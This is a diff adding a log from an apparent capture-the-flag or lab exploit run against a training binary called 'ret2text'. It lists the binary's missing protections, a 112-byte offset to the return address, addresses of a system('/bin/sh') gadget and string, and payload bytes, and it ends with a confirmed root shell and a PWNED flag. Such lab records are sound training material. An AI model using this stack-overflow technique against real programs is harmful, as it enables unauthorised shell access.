@@ -1,0 +1,19 @@
+
+==============================================================================
+  01_ret2text/ret2text
+==============================================================================
+RELRO:      Partial RELRO
+Stack:      No canary found
+NX:         NX enabled
+PIE:        No PIE (0x8048000)
+Stripped:   No
+Debuginfo:  Yes
+[*] offset to return address : 112
+[*] system('/bin/sh') gadget : 0x804863a
+[*] '/bin/sh' string         : 0x8048763
+[*] payload (116 bytes): 3a860408
+[x] Starting local process '/workspace/01_ret2text/ret2text'
+[+] Starting local process '/workspace/01_ret2text/ret2text': pid 8
+[+] [ret2text] shell confirmed: Maybe I will tell you next time !PWNED::ret2text
+    uid=0(root) gid=0(root) groups=0(root)
+[*] Stopped process '/workspace/01_ret2text/ret2text' (pid 8)
